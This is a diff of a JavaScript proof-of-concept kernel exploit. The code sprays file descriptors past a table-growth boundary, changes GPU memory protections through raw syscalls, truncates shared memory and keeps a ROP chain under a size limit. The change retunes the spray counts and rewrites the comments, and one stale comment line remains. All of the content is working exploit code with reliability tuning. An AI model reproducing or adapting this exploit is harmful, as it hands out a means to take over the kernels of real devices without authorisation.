@@ -29,8 +29,8 @@ const P756_SHMBIG = 0x200000;
 const P756_GC_SUBMIT = 0xc0108102;
 const P756_PAT = 0x4141414141414141n;
 const P756_PRE_TOTAL = 4000;
-const P756_POST_TOTAL = 5218;
-const P756_TOTAL_DUPS = P756_PRE_TOTAL + P756_POST_TOTAL; // 9218 (POST bumped for aggressive donor-freshness)
+const P756_POST_TOTAL = 4220;
+const P756_TOTAL_DUPS = P756_PRE_TOTAL + P756_POST_TOTAL; // 8220 (primary donor-freshness)
 const P756_REFERENCE_FIRST_DUP = 14; // fat/fat-like boots start at firstDup=17; fdAlign compensates the 3-fd offset
 const P756_CLOSE_PER_ROUND = 690;
 const P756_FAKE_FLAGS = 0x1234567b;
@@ -718,18 +718,17 @@ function poc_run() {
     // Donor-freshness fix (GrumpyImpala AGGRESSIVE): free the forged donors just UNDER the 5120
     // fdgrowtable boundary so the decisive growth fires ~27 dups later on FRESH donor pages
     // (staleness 1025->~27, vs 447 for the net-zero variant that under-delivered at p24~18).
-    // d9a=1080 keeps preEndFd(4013)+d9a < boundary; paired POST_TOTAL=5218 keeps closeEnabled valid.
-    calls.push({ raw: p756DupRaw(t, q.zeroFd, 1080), tag: 'd9a' });
+    // d9a=660: primary donor-freshness (staleness ~447); keeps R9 chain under ROP_LIMIT.
+    calls.push({ raw: p756DupRaw(t, q.zeroFd, 660), tag: 'd9a' });
     calls.push(p756S(74, [P756_P, P756_VPLEN, P756_PROT_R | P756_PROT_W | P756_PROT_GPU_R], 'mprotectCOW'));
     calls.push(p756S(74, [P756_P, P756_VPLEN, P756_PROT_R | P756_PROT_W | P756_PROT_GPU_R | P756_PROT_GPU_W], 'mprotectGPUW'));
     calls.push(p756S(480, [q.shmFd, 0], 'trunc0'));
     calls.push(p756S(74, [P756_P2, P756_VPLEN, P756_PROT_R | P756_PROT_W | P756_PROT_GPU_R], 'mprotectCOW2'));
     calls.push(p756S(74, [P756_P2, P756_VPLEN, P756_PROT_R | P756_PROT_W | P756_PROT_GPU_R | P756_PROT_GPU_W], 'mprotectGPUW2'));
     calls.push(p756S(480, [q.shm2Fd, 0], 'trunc2'));
-    // d9b=598 (original): after the free at ~fd 5093, these cross the 5120 growth boundary at +27
-    // (growth fires fresh). R9 total 1080+598=1678 = +998 vs original, matched by POST_TOTAL +998
+    // d9b=20: primary donor-freshness. R9 total 660+20=680 (original) = fits ROP_LIMIT.
     // so closeEnabled (cnt === TOTAL_DUPS - fdAlign) stays true and cleanup-close doesn't leak.
-    calls.push({ raw: p756DupRaw(t, q.zeroFd, 598), tag: 'd9b' });
+    calls.push({ raw: p756DupRaw(t, q.zeroFd, 20), tag: 'd9b' });
     calls.push(p756E());
     q.ridx = {}; calls.forEach((c, i) => { if (c.tag) q.ridx[c.tag] = i + 1; });
     return calls;
